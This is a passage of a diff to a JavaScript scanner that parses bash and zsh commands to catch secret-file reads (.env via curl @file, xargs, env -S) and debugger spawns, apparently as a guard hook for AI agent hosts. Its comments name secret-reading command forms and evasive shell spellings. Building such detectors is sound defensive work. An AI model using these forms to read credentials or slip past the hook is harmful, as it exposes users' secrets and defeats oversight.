 //   gh api -F/--field key=@path   (`-f`/`--raw-field` never reads a file; `@-` is stdin)
 //   http / https (httpie) items   key=@path  key:=@path  key==@path  Header:@path  key@path[;type=…]
@@ -4451,6 +5651,13 @@ function requestItemSecretRead(base, operands) {
 
 // `NAME=value`, or bash's appending `NAME+=value`.
 const ASSIGNMENT_RE = /^[A-Za-z_][A-Za-z0-9_]*\+?=/;
+// The further reading's prefix assignment: bash and zsh also take `NAME+=value`
+// and a subscripted `NAME[sub]=value` / `NAME[sub]+=value` in front of a command
+// and run the command. A subscript may hold brackets (`a[b[1]]=x`), so the
+// bracket span is greedy; one word, so the span ends inside it. bash keeps a
+// subscript's blanks in the word (`a[x y]=1`): the tokenizer's `[` branch
+// joins those under this reading (subscriptClose).
+const FURTHER_ASSIGNMENT_RE = /^[A-Za-z_][A-Za-z0-9_]*(\[[\s\S]*\])?\+?=/;
 // Builtins whose `NAME=value` operands set (and may export) a variable.
 const DECLARATION_BUILTINS = new Set(['export', 'declare', 'typeset', 'local', 'readonly']);
 
@@ -4616,26 +5823,36 @@ function pushSplitWords(pending, value, source) {
 // read with the next one last, and returns the words it popped, in order. The
 // walk is the one before #5514, with one addition: `env -S STRING` puts the
 // words STRING splits into where the option stood, and env goes on reading
-// options (#5514).
-function skipWrapperArgs(pending, spec) {
+// options (#5514). `splitting` is false for a walk that must keep word indices (launchedCommandIndex).
+function skipWrapperArgs(pending, spec, splitting = envSReading.split) {
   const top = () => pending[pending.length - 1].text;
+  const assigns = spec.assigns === true ? ASSIGNMENT_RE : spec.assigns;
   const taken = [];
   const take = () => {
     const word = pending.pop();
     if (word !== undefined) taken.push(word);
     return word;
   };
+  if (spec.count) {
+    take();
+    return taken;
+  }
+  // Whether the word popped last is `--` (dashDashEndsAssigns).
+  const afterDashDash = () => taken.length > 0 && taken[taken.length - 1].text === '--';
   let optionsEnded = false;
   let sawAssignment = false;
   while (pending.length) {
     const text = top();
-    if (spec.assigns && ASSIGNMENT_RE.test(text)) {
+    // While the wrapper reads options, a word starting with `-` is one, `=` or not (`--unset=A`, `--split-string=…`);
+    // env's end at its first assignment, sudo's do not.
+    const optionWord = !optionsEnded && !(spec.dash && sawAssignment) && text.length > 1 && text.startsWith('-');
+    if (assigns && !optionWord && !(spec.dashDashEndsAssigns && afterDashDash()) && assigns.test(text)) {
       sawAssignment = true;
       take();
     } else if (!optionsEnded && text === '--') {
       optionsEnded = true;
       take();
-    } else if (spec.dash && !optionsEnded && !sawAssignment && text === '-') {
+    } else if (spec.dash && !sawAssignment && text === '-' && (!optionsEnded || (afterDashDash() && dashAfterEndIsOption()))) {
       // GNU env: a lone `-` is `-i` (#6749) while options are read, which stops at the
       // first assignment; the command word is still ahead.
       take();
@@ -4643,7 +5860,7 @@ function skipWrapperArgs(pending, spec) {
       const word = take();
       const split = splitOptionValue(text, spec);
       if (split !== undefined) splitSeen = true;
-      if (split === undefined || !envSReading.split) {
+      if (split === undefined || !splitting) {
         if (wrapperOptionWidth(text, spec) === 2) take();
       } else if (split === null) {
         const value = take();
@@ -4674,6 +5891,58 @@ function wrapperReadValues(words, start, end, spec) {
     }
   }
   return values;
+}
+
+// Whether env's lone `-` right after `--` is read as GNU's `-i` in this pass (envDashAfterEnd).
+function dashAfterEndIsOption() {
+  if (!furtherReading) return false;
+  envDashAfterEndSeen = true;
+  return envDashAfterEnd;
+}
+
+// Pops the words in front of a command off `pending`: `VAR=val` assignments and,
+// under the further reading, the reserved words in front of them and the wider
+// assignment forms (`A+=b`, `a[0]=x`). The assignments go into `prefix` (#6445).
+function skipShellPrefixes(pending, prefix) {
+  if (furtherReading) pending.length -= reservedWordCount(pending);
+  while (pending.length && isPrefixAssignment(pending[pending.length - 1].text)) prefix.push(pending.pop());
+}
+
+// How many words from the top of `pending` (the next word last) are reserved
+// words a command can follow.
+function reservedWordCount(pending) {
+  const at = (p) => pending[pending.length - 1 - p];
+  let p = 0;
+  while (p < pending.length && at(p).quoted === 'none') {
+    const text = at(p).text;
+    if (SHELL_COMMAND_KEYWORDS.has(text)) {
+      p++;
+    } else if (LOOP_HEADS.has(text)) {
+      const body = bareWordPosition(pending, p + 2, 'do', 'in');
+      if (body === -1) break;
+      p = body + 1;
+    } else if (text === '[[') {
+      // zsh's short form runs the word after the test: `if [[ x ]] cmd`.
+      const close = bareWordPosition(pending, p + 1, ']]');
+      if (close === -1) break;
+      p = close + 1;
+    } else {
+      break;
+    }
+  }
+  return p;
+}
+
+// Position from the top of `pending` of the first unquoted `text` from `start`,
+// or -1, or -1 at a `stop` first.
+function bareWordPosition(pending, start, text, stop) {
+  for (let p = start; p < pending.length; p++) {
+    const word = pending[pending.length - 1 - p];
+    if (word.quoted !== 'none') continue;
+    if (word.text === text) return p;
+    if (word.text === stop) return -1;
+  }
+  return -1;
 }
 
 // flock's `-c STRING`, in every getopt spelling (#6565): `-c`, a cluster ending in it (`-nc`), `--command` or any
@@ -4728,14 +5997,15 @@ function flockShellScript(pending) {
 const NO_WORDS = Object.freeze([]);
 const prefixAssigns = (prefix) => (prefix.length === 0 ? NO_WORDS : prefix.map((w) => w.text).filter((t) => ASSIGNMENT_RE.test(t)));
 function resolveCommand(words, timeAssigns = true) {
+  const table = furtherReading ? FURTHER_WRAPPERS : WRAPPERS;
   const pending = words.slice().reverse();
   const prefix = [];
   let reads = NO_WORDS;
   let wrappers = NO_WORDS;
-  while (pending.length && ASSIGNMENT_RE.test(pending[pending.length - 1].text)) prefix.push(pending.pop());
+  skipShellPrefixes(pending, prefix);
   while (pending.length) {
     const name = lastSegment(pending[pending.length - 1].text).toLowerCase();
-    const spec = name === 'time' && !timeAssigns ? TIME_WITHOUT_ASSIGNS : WRAPPERS.get(name);
+    const spec = name === 'time' && !timeAssigns ? TIME_WITHOUT_ASSIGNS : table.get(name);
     if (!spec) break;
     if (wrappers === NO_WORDS) wrappers = [];
     wrappers.push(pending.pop());
@@ -4753,6 +6023,9 @@ function resolveCommand(words, timeAssigns = true) {
         reads.push(value);
       }
     }
+    // A `-` env still holds here (`env -- - cmd`, `env A=1 - cmd`) is the program env runs (#6749).
+    if (spec.dash && pending.length && pending[pending.length - 1].text === '-') break;
+    if (spec.keyword) skipShellPrefixes(pending, prefix);
   }
   if (!pending.length && reads.length === 0) return null;
   const head = pending.pop();
@@ -5001,6 +6274,11 @@ const LEADING_RESERVED = new Set(['if', 'then', 'do', 'else', 'elif', 'while', '
 // Builtin prefixes that run a builtin in the current shell, with the options
 // that keep it running (`command -v` only looks the name up).
 const BUILTIN_PREFIXES = new Map([['builtin', ['--']], ['command', ['-p', '--']], ['time', ['-p', '--']]]);
+// zsh's precommand words that run a builtin in the current shell, with how many words each takes, itself included,
+// read under the further reading (#5779): `noglob export …`, `repeat 1 export …`.
+const FURTHER_BUILTIN_PREFIXES = new Map([['noglob', 1], ['nocorrect', 1], ['-', 1], ['repeat', 2]]);
+// Whether a word is a prefix assignment in the current reading: `a[0]=1` is one under the further reading.
+const isPrefixAssignment = (text) => (furtherReading ? FURTHER_ASSIGNMENT_RE : ASSIGNMENT_RE).test(text);
 
 // The index of a segment's command word, past leading reserved words,
 // builtin prefixes and assignment prefixes (words.length when none is left).
@@ -5008,8 +6286,10 @@ function assignmentSegmentStart(words) {
   let i = 0;
   while (i < words.length) {
     const w = words[i];
-    if (ASSIGNMENT_RE.test(w) || LEADING_RESERVED.has(w)) {
+    if (isPrefixAssignment(w) || LEADING_RESERVED.has(w)) {
       i++;
+    } else if (furtherReading && FURTHER_BUILTIN_PREFIXES.has(w)) {
+      i += FURTHER_BUILTIN_PREFIXES.get(w);
     } else if ((w === 'for' || w === 'select') && words[i + 2] === 'do') {
       i += 3; // `for NAME do …` without `in` puts the body in this segment
     } else if (BUILTIN_PREFIXES.has(w)) {
@@ -5020,7 +6300,7 @@ function assignmentSegmentStart(words) {
       break;
     }
   }
-  return i;
+  return Math.min(i, words.length);
 }
 
 // The `NAME=value` words of a script's declaration builtins and bare
@@ -5134,7 +6414,8 @@ function scriptAssignments(tokens, reading, ctx, depth) {
 // Whether a segment starting with the word `first` can reach a branch of scriptAssignments: a word
 // assignmentSegmentStart passes, or one the branches test for.
 function mayStartAssignments(first) {
-  return ASSIGNMENT_RE.test(first) || LEADING_RESERVED.has(first) || BUILTIN_PREFIXES.has(first) || first === 'for'
+  return isPrefixAssignment(first) || LEADING_RESERVED.has(first) || BUILTIN_PREFIXES.has(first) || first === 'for'
+    || (furtherReading && FURTHER_BUILTIN_PREFIXES.has(first))
     || first === 'select' || DECLARATION_BUILTINS.has(first) || first === 'eval' || first === 'source' || first === '.';
 }
 
@@ -5571,7 +6852,7 @@ function startupFileInWords(words) {
   let k = 0;
   while (k < words.length && (LEADING_RESERVED.has(words[k].text) || words[k].text === 'builtin' || words[k].text === 'command')) k++;
   const texts = [];
-  while (k < words.length && ASSIGNMENT_RE.test(words[k].text)) texts.push(words[k++].text);
+  while (k < words.length && isPrefixAssignment(words[k].text)) texts.push(words[k++].text);
   if (k < words.length && DECLARATION_BUILTINS.has(words[k].text)) {
     for (const w of words.slice(k + 1)) if (ASSIGNMENT_RE.test(w.text)) texts.push(w.text);
   }
@@ -6127,7 +7408,7 @@ function scriptsWritten(cmd, ctx, feeds = NO_FEEDS) {
     const joined = cmd.operands.slice(start).map((w) => w.text).join(' ');
     if (!joined.includes('\\')) return [joined];
     charge(ctx, joined.length);
-    const decoded = decodePrintfArgument(joined).text.replaceAll('\0', ' ');
+    const decoded = printfEscapes(joined, 'b').text.replaceAll('\0', ' ');
     return decoded === joined ? [joined] : [joined, decoded];
   }
   if (cmd.base !== 'printf') return [];
@@ -6141,98 +7422,13 @@ function scriptsWritten(cmd, ctx, feeds = NO_FEEDS) {
     const decoded = decodeAnsiCBash(format.replace(/\\0(?![0-7])/g, ' '));
     if (decoded !== format) scripts.push(decoded);
   }
-  const written = printfOutput(texts[0] === '--' ? texts.slice(1) : texts, ctx);
-  if (written !== null && !scripts.includes(written.replaceAll('\0', ' '))) scripts.push(written.replaceAll('\0', ' '));
+  const rest = texts[0] === '--' ? texts.slice(1) : texts;
+  if (!rest.length) return scripts;
+  // Each argument is written once, and each pass over the format is charged before it runs.
+  charge(ctx, rest.slice(1).reduce((n, t) => n + t.length, 0));
+  const written = printfOutput(rest, (n) => charge(ctx, n + 1)).replaceAll('\0', ' ');
+  if (!scripts.includes(written)) scripts.push(written);
   return scripts;
-}
-
-// What printf writes for its format and arguments (#5492): the format run over the arguments as many times as it
-// takes to consume them, ending after a pass that consumes none. `%s`, `%b`, `%c` and `%%` are read; any other
-// conversion (`%d`, `%q`, a flag, width or precision) gives null, which adds no reading. Each pass, and each
-// argument it writes, is charged before it is built.
-function printfOutput(texts, ctx) {
-  if (!texts.length) return null;
-  const [format, ...args] = texts;
-  let out = '';
-  let next = 0;
-  for (;;) {
-    const before = next;
-    charge(ctx, format.length + 1);
-    for (let i = 0; i < format.length; i++) {
-      if (format[i] === '\\') {
-        const escape = printfEscape(format, i, false);
-        out += escape.text;
-        i = escape.end - 1;
-        continue;
-      }
-      if (format[i] !== '%') {
-        out += format[i];
-        continue;
-      }
-      const conversion = format[++i];
-      if (conversion === '%') {
-        out += '%';
-        continue;
-      }
-      if (conversion !== 's' && conversion !== 'b' && conversion !== 'c') return null;
-      const arg = next < args.length ? args[next++] : '';
-      charge(ctx, arg.length);
-      if (conversion === 's') out += arg;
-      else if (conversion === 'c') out += arg.slice(0, 1);
-      else {
-        const decoded = decodePrintfArgument(arg);
-        out += decoded.text;
-        if (decoded.stop) return out;
-      }
-    }
-    if (next === before || next >= args.length) return out;
-  }
-}
-
-// One printf escape, at `str[i]` === '\\', as bash's printf reads it (#5492): in the format (`inArgument` false),
-// `\NNN` is octal and `\c` is written as it stands; in a `%b` argument and echo's operands, `\0NNN` and `\NNN` are
-// octal and `\c` ends the output (`stop`). Both read `\xHH`, `\uHHHH`, `\UHHHHHHHH` and the C escapes, and leave
-// any other backslash as it stands. `end` is the index after the escape.
-const PRINTF_ESCAPES = new Map([
-  ['a', '\x07'], ['b', '\b'], ['e', '\x1b'], ['E', '\x1b'], ['f', '\f'], ['n', '\n'], ['r', '\r'], ['t', '\t'], ['v', '\v'],
-  ['\\', '\\'],
-]);
-const PRINTF_HEX_DIGITS = new Map([['x', 2], ['u', 4], ['U', 8]]);
-function printfEscape(str, i, inArgument) {
-  const c = str[i + 1];
-  if (c === undefined) return { text: '\\', end: i + 1, stop: false };
-  if (PRINTF_ESCAPES.has(c)) return { text: PRINTF_ESCAPES.get(c), end: i + 2, stop: false };
-  if (!inArgument && (c === '"' || c === "'" || c === '?')) return { text: c, end: i + 2, stop: false };
-  if (c === 'c') return inArgument ? { text: '', end: i + 2, stop: true } : { text: '\\c', end: i + 2, stop: false };
-  const from = inArgument && c === '0' ? i + 2 : i + 1;
-  const octal = /^[0-7]{1,3}/.exec(str.slice(from, from + 3));
-  if (octal || from === i + 2) {
-    const digits = octal ? octal[0] : '';
-    return { text: String.fromCharCode(parseInt(digits || '0', 8) & 0xff), end: from + digits.length, stop: false };
-  }
-  const width = PRINTF_HEX_DIGITS.get(c);
-  const hex = width && /^[0-9A-Fa-f]+/.exec(str.slice(i + 2, i + 2 + width));
-  if (hex) {
-    const v = parseInt(hex[0], 16);
-    if (c === 'x' || v <= 0x10ffff) return { text: c === 'x' ? String.fromCharCode(v) : String.fromCodePoint(v), end: i + 2 + hex[0].length, stop: false };
-  }
-  return { text: `\\${c}`, end: i + 2, stop: false };
-}
-
-// A `%b` argument, or echo's operands, with printfEscape's escapes read; `stop` when a `\c` ended it.
-function decodePrintfArgument(text) {
-  let out = '';
-  for (let i = 0; i < text.length; i++) {
-    if (text[i] !== '\\') {
-      out += text[i];
-      continue;
-    }
-    const escape = printfEscape(text, i, true);
-    if (escape.stop) return { text: out, stop: true };
-    out += escape.text;
-    i = escape.end - 1;
-  }
-  return { text: out, stop: false };
 }
 
 // Same rule applied to a `<( … )` / `>( … )` inner script: the scripts its
@@ -6682,7 +7878,7 @@ function scanBashByGrammar(command) {
     const hit = scanByGrammar((c) => findSecretRead(c, 0, ctx), command);
     if (hit !== null) return hit;
     if (braceWordSeen) {
-      const braced = scanBracesByGrammar(command, ctx);
+      const braced = scanBraceWords(() => scanByGrammar((c) => findSecretRead(c, 0, ctx), command));
       if (braced !== null) return braced;
     }
     const spawn = scanByGrammar(findDebuggerCliSpawnEitherWay, command);
@@ -6696,18 +7892,121 @@ function scanBashByGrammar(command) {
   }
 }
 
-// #6142: the grammar scan's secret scan again with each brace word made into its words, as bash makes them,
-// then as zsh does when a group it reads apart was met (braceZshSeen): scanBashReading's order, so a word
-// only the grammar scan reads (a `case` arm in `$( )`) is read as the counting scans read one.
-function scanBracesByGrammar(command, ctx) {
+// #6142: the secret scan `scan` again with each brace word made into its words, as bash makes them, then as
+// zsh does when a group it reads apart was met (braceZshSeen): scanBashReading's order, so a word only the
+// grammar scan reads (a `case` arm in `$( )`), or a command only the further reading finds (`if true; then
+// curl …`, #5779), is read as the counting scans read one.
+function scanBraceWords(scan) {
   bracesSpliced = 'bash';
   try {
-    const bash = scanByGrammar((c) => findSecretRead(c, 0, ctx), command);
+    const bash = scan();
     if (bash !== null || !braceZshSeen) return bash;
     bracesSpliced = 'zsh';
-    return scanByGrammar((c) => findSecretRead(c, 0, ctx), command);
+    return scan();
   } finally {
     bracesSpliced = false;
+  }
+}
+
+// The further reading of `command` (#5779, furtherReading): the secret and debugger-spawn scans again, with the command
+// resolved past the words the plain walk stops at. main runs it after scanBashReadings allowed, so it can add a denial
+// and cannot lose one. It reads an `env -S` string unsplit, then split by each splitting reading once it met a split
+// option, judging the #4432 line under each. It runs without bash's subscript joins, then with them if that pass saw
+// where a join could start; when one met a raw `{name}` right before `&>` (namedFdAmpSeen), each that ran again, taking
+// zsh's named fd there (namedFdBeforeAmp); when one met a run of `$` whose reading a `\$` or an even count changes
+// (dollarRunChoiceSeen), each ran again with a `\$` counted in the run (dollarRunsBlind). The passes run on one budget
+// of their own the size the plain scans get (`budget`, `separatorBudget` and `workBudget` are for tests). A secret scan that met a
+// brace group runs again with the group's words (scanBraceWords), and each pass that met a span ends with the grammar
+// scan (#5267), as a reading does. Its verdict:
+//   - a stack overflow or a spent budget, the git work budget (MAX_SCAN_WORK) included, is `command-too-complex` (an overflow in
+//     the spawn scan is thrown, as from scanDebuggerSpawn);
+//   - any other error is a scan error: null, and furtherThrew set, so main gives
+//     the command the host's crash policy (#5784).
+// A hook timeout is the adapter's: Claude Code reads it as no decision; Pi refuses.
+let furtherThrew = false;
+// Runs `read` with env's `-` right after `--` taken as GNU's `-i`, when a pass met one; null otherwise.
+function underGnuEnvDash(read) {
+  if (!envDashAfterEndSeen) return null;
+  envDashAfterEnd = true;
+  try {
+    return read();
+  } finally {
+    envDashAfterEnd = false;
+  }
+}
+function scanFurtherReading(command, budget = MAX_SCAN_CHARACTERS, separatorBudget = MAX_SCAN_SEPARATORS, workBudget = MAX_SCAN_WORK) {
+  // Each pair is [namedFdBeforeAmp, subscriptJoins]. The loop runs them read as written, then again with
+  // dollarRunsBlind once a pass met a run of `$` whose reading a `\$` or an even count changes
+  // (dollarRunChoiceSeen); its first line skips a pair whose condition no earlier pass met.
+  const passes = [[false, false], [false, true], [true, false], [true, true]];
+  setCommandBudget(budget, separatorBudget, workBudget);
+  const ctx = newScanContext();
+  furtherThrew = false;
+  budgetHeld = true;
+  envSReading = ENV_S_READINGS[0];
+  exemption.bashReadOnly = null;
+  furtherReading = true;
+  joinCandidate = false;
+  namedFdAmpSeen = false;
+  envDashAfterEndSeen = false;
+  dollarRunChoiceSeen = false;
+  // Each scan runs under its own catch, as scanBashReadings runs its own, so one
+  // that throws leaves the scans and the pass after it their say.
+  const attempt = (scan) => {
+    try {
+      return scan();
+    } catch (e) {
+      if (e instanceof RangeError || e === SCAN_BUDGET_SPENT || e instanceof ScanLimitError) throw e;
+      furtherThrew = true;
+      return null;
+    }
+  };
+  try {
+    for (const [ampFd, joins, blind] of [...passes.map((p) => [...p, false]), ...passes.map((p) => [...p, true])]) {
+      if ((joins && !joinCandidate) || (ampFd && !namedFdAmpSeen) || (blind && !dollarRunChoiceSeen)) continue;
+      dollarRunsBlind = blind;
+      namedFdBeforeAmp = ampFd;
+      subscriptJoins = joins;
+      spanSeen = false;
+      splitSeen = false;
+      const readAsWritten = () => attempt(() => findSecretRead(command, 0, ctx)) || attempt(() => findSecretReadUnderOtherReadings(command, ctx));
+      const secretRead = () => {
+        braceWordSeen = false;
+        braceZshSeen = false;
+        const hit = readAsWritten();
+        return hit !== null || !braceWordSeen ? hit : scanBraceWords(readAsWritten);
+      };
+      // The `env -S` readings run as in scanBashReadings: the splitting ones once a split option was met.
+      for (const r of ENV_S_READINGS) {
+        if (r.runs === 'split' && !splitSeen) continue;
+        if (r.runs === 'split-or-throw' && !splitSeen && !furtherThrew) continue;
+        envSReading = r;
+        if (r.split) exemption.bashReadOnly = null;
+        const hit = secretRead() || underGnuEnvDash(secretRead);
+        if (hit !== null) return hit;
+        const spawn = attempt(() => findDebuggerCliSpawnEitherWay(command));
+        if (spawn !== null) return { code: 'debugger-cli-spawn', text: spawn };
+      }
+      envSReading = ENV_S_READINGS[0];
+      commandWork = ctx.work; // scanBashByGrammar's own work state starts from it, and leaves what it spent there
+      const grammar = attempt(() => scanBashByGrammar(command));
+      ctx.work = commandWork;
+      if (grammar !== null) return grammar;
+      budgetHeld = true; // scanBashByGrammar lets it go
+    }
+    return null;
+  } catch (e) {
+    if (e instanceof RangeError) throw e;
+    if (e === SCAN_BUDGET_SPENT || e instanceof ScanLimitError) return { code: 'command-too-complex', text: '' };
+    furtherThrew = true;
+    return null;
+  } finally {
+    budgetHeld = false;
+    furtherReading = false;
+    subscriptJoins = false;
+    namedFdBeforeAmp = false;
+    dollarRunsBlind = false;
+    envSReading = ENV_S_READINGS[1];
   }
 }
 
@@ -6884,7 +8183,7 @@ let overflowedTexts = new Map();
 // splitting `env -S` reading the debugger-spawn check charges characters as well
 // (#5514): it recurses into `eval` and shell bodies once per reading.
 function tokenizeCharged(str, reading, chargeCharacters = false) {
-  const key = `${reading}|${heredocBodiesSkippedInSpans}|${heredocTagsAsWords}|${heredocBraceTags}|${orphanBodies}`;
+  const key = `${reading}|${heredocBodiesSkippedInSpans}|${heredocTagsAsWords}|${heredocBraceTags}|${orphanBodies}|${furtherReading}|${subscriptJoins}|${namedFdBeforeAmp}|${dollarRunsBlind}`;
   if (overflowedTexts.has(key) && overflowedTexts.get(key).has(str)) throw new RangeError('tokenize overflowed on this text before');
   if (chargeCharacters) chargeScan(str.length);
   let result;
@@ -7557,7 +8856,10 @@ function scanScript({ tokens, nested, unreadable }, depth, reading, ctx, unseenA
           const inner = resolveCommand([...variant.split(/\s+/).filter(Boolean).map((text) => ({ text })), ...operands]);
           let found = null;
           if (inner && SHELL_INTERPRETERS.has(inner.base)) found = scanShellInterpreter(inner.operands, heredocs, hereStrings, s, bySeg, sepAfter, depth, reading, ctx);
-          else if (inner && inner.base === 'xargs') found = scanXargsPipe(inner.operands, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings);
+          else if (inner && XARGS_COMMANDS.has(inner.base)) {
+            found = scanXargsPipe(inner.operands, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings)
+              || scanXargsPipeWords(inner.operands, s, bySeg, sepAfter, depth, reading, ctx);
+          }
           if (found) return found;
         }
       }
@@ -7588,9 +8890,10 @@ function scanScript({ tokens, nested, unreadable }, depth, reading, ctx, unseenA
       }
 
       // xargs turns stdin file names into a sub-command's operands, also behind a reserved word (`then xargs cat`).
-      const xargsCmd = base === 'xargs' ? cmd : heads[s] !== null && heads[s].cmd !== null && heads[s].cmd.base === 'xargs' ? heads[s].cmd : null;
+      const xargsCmd = XARGS_COMMANDS.has(base) ? cmd : heads[s] !== null && heads[s].cmd !== null && XARGS_COMMANDS.has(heads[s].cmd.base) ? heads[s].cmd : null;
       if (xargsCmd !== null) {
-        const hit = scanXargsPipe(xargsCmd.operands, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings);
+        const hit = scanXargsPipe(xargsCmd.operands, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings)
+          || scanXargsPipeWords(xargsCmd.operands, s, bySeg, sepAfter, depth, reading, ctx);
         if (hit) return hit;
         // `.env` given to xargs itself (`xargs -a .env cat`) is an ordinary
         // operand — fall through to the operand check below.
@@ -7667,7 +8970,8 @@ function scanScript({ tokens, nested, unreadable }, depth, reading, ctx, unseenA
       for (let k = 0; k < operands.length; k++) {
         if (nameOnly.has(k)) continue;
         const named = operandSecretMatch(operands[k].text);
-        if (named !== null) return secretRead(named);
+        if (named !== null) return secretRead(named[0] !== '@' && curlOperandOpensSecret(base, operands, k) ? curlOpened : named);
+        if (curlOperandOpensSecret(base, operands, k)) return secretRead(curlOpened);
       }
 
       // Only the reading that resolved the command, with every assignment `time` took in scope, starts what its
@@ -7675,7 +8979,7 @@ function scanScript({ tokens, nested, unreadable }, depth, reading, ctx, unseenA
       // before #5492 never read launcher operands; started there, they would run without those assignments, and
       // both readings starting each would double the work at every `time` stage.
       if (cmd === cmds[cmds.length - 1] && readsLauncherOperands(base)) {
-        const hit = scanLauncherOperands(operands, nameOnly, heredocs, hereStrings, s, bySeg, sepAfter, depth, reading, ctx);
+        const hit = scanLauncherOperands(base, operands, nameOnly, heredocs, hereStrings, s, bySeg, sepAfter, depth, reading, ctx);
         if (hit) return hit;
       }
     }
@@ -7707,14 +9011,15 @@ function scanSource(operands, heredocs, hereStrings, s, bySeg, sepAfter, depth, 
 }
 
 // Commands with a rule of their own for what they launch (GNU `parallel` too, #6419), which scanLauncherOperands
-// leaves to that rule; and the reserved words and `coproc` of #6138, documented gaps of their own that it leaves as
-// they were.
-const LAUNCHING_BASES = new Set(['git', 'git.exe', ...SSH_CLIENTS, ...SHELL_INTERPRETERS, 'eval', 'source', '.', 'xargs',
+// leaves to that rule; and the reserved words and `coproc` of #6138, whose command the further reading (#5779)
+// resolves instead.
+const LAUNCHING_BASES = new Set(['git', 'git.exe', ...SSH_CLIENTS, ...SHELL_INTERPRETERS, 'eval', 'source', '.', ...XARGS_COMMANDS,
   'find', 'find.exe', 'watch', 'if', 'then', 'else', 'elif', 'while', 'until', 'do', '!', 'coproc', 'parallel']);
 // Operand words that start a command when another command runs them (#5492): git, a shell and an ssh client by
 // their last path segment, and eval, xargs, find, watch, dd and the wrappers only as the bare word or an absolute
 // path (bareLauncherName), so a relative path or URL ending in one (`packages/watch`, `https://x/eval`) starts nothing.
-const LAUNCHER_WORDS = new Set(['eval', 'xargs', 'find', 'find.exe', 'watch', 'dd', 'dd.exe', ...WRAPPERS.keys()]);
+const WRAPPER_WORDS = [...WRAPPERS.keys(), ...G_WRAPPERS.map((name) => `g${name}`), 'gtime'];
+const LAUNCHER_WORDS = new Set(['eval', ...XARGS_COMMANDS, 'find', 'find.exe', 'watch', 'dd', 'dd.exe', ...WRAPPER_WORDS]);
 function isLauncherWord(text) {
   const name = lastSegment(text).toLowerCase();
   return name === 'git' || name === 'git.exe' || SSH_CLIENTS.has(name) || SHELL_INTERPRETERS.has(name)
@@ -7737,9 +9042,12 @@ function bareLauncherName(text) {
 // segment's pipe): starting each of them here too would cost exponentially many rescans. Every other launcher word
 // is started here, with the segment's pipe, which a rescan does not have, and so is a re-entering one when the
 // segment is piped into (the work meter bounds the extra starts).
-const REENTERING_WORDS = new Set(['dd', 'dd.exe', ...WRAPPERS.keys()]);
-const XARGS_REENTERING_WORDS = new Set([...REENTERING_WORDS, 'xargs', 'find', 'find.exe', 'watch']);
-function scanLauncherOperands(operands, nameOnly, heredocs, hereStrings, s, bySeg, sepAfter, depth, reading, ctx) {
+// Under a CURL_WORD_LAUNCHERS command a curl started here is not scanned again: markCurlArguments has read which of
+// the segment's words are its arguments, and there `exec` may be a subcommand or a package, not the shell's `exec`
+// (`docker exec curl grep 'x@.env' f`, `npm install exec curl …`, #5779).
+const REENTERING_WORDS = new Set(['dd', 'dd.exe', ...WRAPPER_WORDS]);
+const XARGS_REENTERING_WORDS = new Set([...REENTERING_WORDS, ...XARGS_COMMANDS, 'find', 'find.exe', 'watch']);
+function scanLauncherOperands(base, operands, nameOnly, heredocs, hereStrings, s, bySeg, sepAfter, depth, reading, ctx) {
   // Set up at the first launcher word: most commands have none.
   let covered = null;
   let piped = false;
@@ -7763,11 +9071,12 @@ function scanLauncherOperands(operands, nameOnly, heredocs, hereStrings, s, bySe
     if (!piped) cover(launched, REENTERING_WORDS);
     // The wrappers the launched command resolves through start nothing this launch does not (`x env time X=1 y …`).
     for (const w of launched === null ? [] : launched.wrappers) covered.add(w);
-    if (launched !== null && launched.base === 'xargs') {
+    if (launched !== null && XARGS_COMMANDS.has(launched.base)) {
       const { subIdx } = xargsSubCommand(launched.operands);
       if (subIdx !== -1) cover(resolveCommand(launched.operands.slice(subIdx)), XARGS_REENTERING_WORDS);
     }
-    const hit = scanLaunchedCommand(tail, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings);
+    const curlRead = launched !== null && CURL_COMMANDS.has(launched.base) && CURL_WORD_LAUNCHERS.has(launcherKey(base));
+    const hit = scanLaunchedCommand(tail, s, bySeg, sepAfter, depth, reading, ctx, heredocs, hereStrings, !curlRead);
     if (hit) return hit;
   }
   return null;
@@ -7945,23 +9254,26 @@ function findDebuggerCliSpawnUnder(command, depth, reading) {
 
 // bash's reading of a shell's leading options (#5492): `c` anywhere in a `-` or `+` cluster is mode c (`-xc`, `+c`),
 // an `s` reads the script from stdin (`-s`, `-xs`), each `o` / `O` in one takes the next word as its value
-// (`-coo a b`), so do `--rcfile` / `--init-file`, any other long option takes none (`--norc`), and `--` or `-`
+// (`-coo a b`), a lone `+` is an option too, `--rcfile` / `--init-file` take one, any other long option takes none (`--norc`), and `--` or `-`
 // ends them. `operand` is the index of the first word after them, or -1. With `oneDashLong`, a bash long option
 // spelled with one dash (`-rcfile FILE`, `-norc`), which bash also takes, is read as that option, not as a cluster.
+// With `longsEnd`, no long option follows a `c`, as bash takes them before every cluster: a later `--word` takes no
+// value and a later `-norc` is a cluster. `from` starts the walk at a word already known to be the shell's `-c`.
 const BASH_LONG_OPTIONS = new Set(['debug', 'debugger', 'dump-po-strings', 'dump-strings', 'help', 'init-file', 'login',
   'noediting', 'noprofile', 'norc', 'posix', 'pretty-print', 'protected', 'rcfile', 'restricted', 'rpm-requires',
   'verbose', 'version', 'wordexp']);
-function shellOptions(operands, oneDashLong = false) {
-  let modeC = false;
+function shellOptions(operands, { oneDashLong = false, longsEnd = false, from = -1 } = {}) {
+  let modeC = from !== -1;
   let stdin = false;
-  for (let k = 0; k < operands.length; k++) {
+  for (let k = Math.max(from, 0); k < operands.length; k++) {
+    const longs = !(longsEnd && modeC);
     const t = operands[k].text;
     if (t === '--' || t === '-') return { modeC, stdin, operand: k + 1 < operands.length ? k + 1 : -1 };
     if (t.startsWith('--')) {
-      if (SHELL_VALUE_FLAGS.has(t)) k++;
-    } else if (oneDashLong && t[0] === '-' && BASH_LONG_OPTIONS.has(t.slice(1))) {
+      if (longs && SHELL_VALUE_FLAGS.has(t)) k++;
+    } else if (oneDashLong && longs && t[0] === '-' && BASH_LONG_OPTIONS.has(t.slice(1))) {
       if (SHELL_VALUE_FLAGS.has(`-${t}`)) k++;
-    } else if (t.length > 1 && (t[0] === '-' || t[0] === '+')) {
+    } else if (t[0] === '-' || t[0] === '+') {
       for (let i = 1; i < t.length; i++) {
         if (t[i] === 'c') modeC = true;
         else if (t[i] === 's') stdin = true;
@@ -7976,7 +9288,7 @@ function shellOptions(operands, oneDashLong = false) {
